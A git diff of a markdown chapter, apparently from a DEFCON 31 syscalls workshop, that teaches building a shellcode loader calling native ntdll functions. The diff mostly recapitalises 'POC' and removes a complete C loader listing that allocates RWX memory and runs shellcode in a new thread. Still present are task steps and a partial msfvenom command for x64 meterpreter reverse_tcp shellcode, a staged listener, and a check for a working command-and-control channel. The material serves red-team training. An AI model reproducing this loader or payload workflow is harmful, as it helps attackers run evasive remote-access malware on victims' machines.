@@ -9,9 +9,9 @@ The **code template** for this tutorial can be found [**here**](https://github.c
 ### Build NTAPI-Loader
 | Task Nr. | Task Description |
 | :---:    | ---              |
-| 1         | Download the NTAPI loader poc for this chapter.                 |
-| 2         | The code in the poc is partially complete. Following the instructions in this playbook, you need to finish the part where the four native functions are loaded from ntdll.dll by using ``GetProcAddress``.                 |
-| 3         | Then create x64 meterpreter shellcode, copy it into the poc and compile it.                 |
+| 1         | Download the NTAPI loader POC for this chapter.                 |
+| 2         | The code in the POC is partially complete. Following the instructions in this playbook, you need to finish the part where the four native functions are loaded from ntdll.dll by using ``GetProcAddress``.                 |
+| 3         | Then create x64 meterpreter shellcode, copy it into the POC and compile it.                 |
 | 4         | Create and run a staged x64 meterpreter listener using msfconsole.                 |
 | 5         | Run your compiled .exe and check that a stable command and control channel opens.                  |
 
@@ -22,7 +22,7 @@ The **code template** for this tutorial can be found [**here**](https://github.c
 | 7         | Use **x64dbg** to debug or analyse the NTAPI-Loader. <ul><li>Check which Win32 APIs and native APIs are being imported. If they are being imported, from which module or memory location are they being imported? Is the result what you expected?</li><li>Check from which module or memory location the syscalls for the four APIs used are being executed. Is the result what you expected? </li><li>etc.</li></ul>                 |
 
 ## Visual Studio
-In this poc, the four Win32 APIs from the Win32-API loader are replaced with the corresponding native functions.
+In this POC, the four Win32 APIs from the Win32-API loader are replaced with the corresponding native functions.
 - Memory allocation, ``VirtualAlloc`` is replaced by **``NtAllocateVirtualMemory``**.
 - Write shellcode to memory, ``WriteProcessMemory`` is replaced by **``NtWriteVirtualMemory``**.
 - Shellcode execution, ``CreateThread`` is replaced by **``NtCreateThreadEx``**.
@@ -35,7 +35,7 @@ A few words about the functionality of the NTAPI-Loader code. Unlike the Windows
 
 But if we use the native APIs directly, without the help of the Win32 APIs, it is a bit more complicated and additional code has to be used in the NTAPI-Loader. The reason for this is that the Windows headers or libraries do not support the direct use of native functions, so we have to implement the required code manually. Which means to be able to use native funtions in the NTAPI-Loader we have to get the memory address of each native function from ``ntdll.dll`` at runtime. 
 
-First we need to define the function pointers for all the native functions we need. For example, ``typedef NTSTATUS(WINAPI* PNTALLOCATEVIRTUALMEMORY)(HANDLE, PVOID*, ULONG_PTR, PSIZE_T, ULONG, ULONG);`` creates a new type ``PNTALLOCATEVIRTUALMEMORY`` which is a function pointer of type ``NTSTATUS``. In general, a function pointer is a type of pointer that points to a function instead of a data value or an array. It holds the memory address of a function, and using this pointer, we can call the function. This part is already fully implemented in the NTAPI-Loader poc.
+First we need to define the function pointers for all the native functions we need. For example, ``typedef NTSTATUS(WINAPI* PNTALLOCATEVIRTUALMEMORY)(HANDLE, PVOID*, ULONG_PTR, PSIZE_T, ULONG, ULONG);`` creates a new type ``PNTALLOCATEVIRTUALMEMORY`` which is a function pointer of type ``NTSTATUS``. In general, a function pointer is a type of pointer that points to a function instead of a data value or an array. It holds the memory address of a function, and using this pointer, we can call the function. This part is already fully implemented in the NTAPI-Loader POC.
 <details>
     
  ```C
@@ -53,7 +53,7 @@ The second step is to get the memory address of each native function from ``ntdl
 In simple words, ``NtAllocateVirtualMemory`` is declared as a function pointer of type ``PNTALLOCATEVIRTUALMEMORY`` and it holds the memory address of the ``NtAllocateVirtualMemory`` function as it is loaded into the current process from ``ntdll.dll``. So when we call ``NtAllocateVirtualMemory`` in the NTAPI-Loader code, we are actually calling the function from ``ntdll.dll`` at the memory address stored in the ``NtAllocateVirtualMemory`` function pointer.
 
 #### `Task`
-This **code part is not finished** and **must be completed by the workshop attendee**. In the NTAPI-Loader poc you will see, that the code for the native function ``NtAllocateVirtualMemory`` is already written and based on that schema you have to complete it for the other three native functions ``NtWriteVirtualMemory``, ``NtCreateThreadEx`` and ``NtWaitForSingleObject``.
+This **code part is not finished** and **must be completed by the workshop attendee**. In the NTAPI-Loader POC you will see, that the code for the native function ``NtAllocateVirtualMemory`` is already written and based on that schema you have to complete it for the other three native functions ``NtWriteVirtualMemory``, ``NtCreateThreadEx`` and ``NtWaitForSingleObject``.
 <details>
     
 ```C
@@ -90,57 +90,7 @@ Shellcode declaration same as before in the Win32-API loader.
 
     
      
-Here is the **complete code** to be completed by the student, but you can also find it already implemented in the code poc for this chapter.
-<details>
-    
-```C
-#include <stdio.h>
-#include <windows.h>
 
-// Define typedefs for function pointers to the native API functions we'll be using.
-// These match the function signatures of the respective functions.
-typedef NTSTATUS(WINAPI* PNTALLOCATEVIRTUALMEMORY)(HANDLE, PVOID*, ULONG_PTR, PSIZE_T, ULONG, ULONG);
-typedef NTSTATUS(NTAPI* PNTWRITEVIRTUALMEMORY)(HANDLE, PVOID, PVOID, SIZE_T, PSIZE_T);
-typedef NTSTATUS(NTAPI* PNTCREATETHREADEX)(PHANDLE, ACCESS_MASK, PVOID, HANDLE, PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
-typedef NTSTATUS(NTAPI* PNTWAITFORSINGLEOBJECT)(HANDLE, BOOLEAN, PLARGE_INTEGER);
-
-int main() {
-    // This is placeholder shellcode. In a real use case, this would be replaced with actual shellcode
-    // that you want to inject and execute. The shellcode is stored as an array of unsigned characters.
-    unsigned char code[] = "\xfc\x48\x83";
-
-    // Here we load the native API functions from ntdll.dll using GetProcAddress, which retrieves the address of an exported function
-    // or variable from the specified dynamic-link library (DLL). The return value is then cast to the appropriate function pointer typedef.
-    PNTALLOCATEVIRTUALMEMORY NtAllocateVirtualMemory = (PNTALLOCATEVIRTUALMEMORY)GetProcAddress(GetModuleHandleA("ntdll.dll"), "NtAllocateVirtualMemory");
-    
-
-    // Allocate a region of virtual memory with PAGE_EXECUTE_READWRITE permissions to store the shellcode.
-    // NtAllocateVirtualMemory is a function that reserves, commits, or changes the state of a region of memory within the virtual address space of a specified process.
-    // 'exec' will hold the base address of the allocated memory region.
-    void* exec = NULL;
-    SIZE_T size = sizeof(code);
-    NtAllocateVirtualMemory(GetCurrentProcess(), &exec, 0, &size, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
-
-    // Copy the shellcode into the allocated memory region.
-    // NtWriteVirtualMemory is a function that writes into the virtual address space of a specified process.
-    SIZE_T bytesWritten;
-    NtWriteVirtualMemory(GetCurrentProcess(), exec, code, sizeof(code), &bytesWritten);
-
-    // Execute the shellcode in memory using a new thread.
-    // NtCreateThreadEx is a function that creates a new thread for a process.
-    // The new thread starts execution by calling the function at the start address specified in the lpStartAddress parameter. 
-    HANDLE hThread;
-    NtCreateThreadEx(&hThread, GENERIC_EXECUTE, NULL, GetCurrentProcess(), exec, exec, FALSE, 0, 0, 0, NULL);
-
-    // Wait for the thread to finish executing.
-    // NtWaitForSingleObject is a function that waits until the specified object is in the signaled state or the time-out interval elapses.
-    NtWaitForSingleObject(hThread, FALSE, NULL);
-
-    // Return 0 to indicate successful execution of the program.
-    return 0;
-}
-```
-</details>
 
     
 ## Meterpreter Shellcode
@@ -157,7 +107,7 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=IPv4_Redirector_or_IPv4_Ka
 <img width="696" alt="02" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/f61ce8c6-06f2-4b02-bcc5-d401d6f157f4">
 </p>
 
-The shellcode can then be copied into the NTAPI-Loader poc by replacing the placeholder at the unsigned char, and the poc can be compiled as an x64 release.
+The shellcode can then be copied into the NTAPI-Loader POC by replacing the placeholder at the unsigned char, and the POC can be compiled as an x64 release.
 <p align="center">
 <img width="479" alt="03" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/9b89ca2e-ac2f-4ed5-8c0f-44e2cd23142b">
 </p>
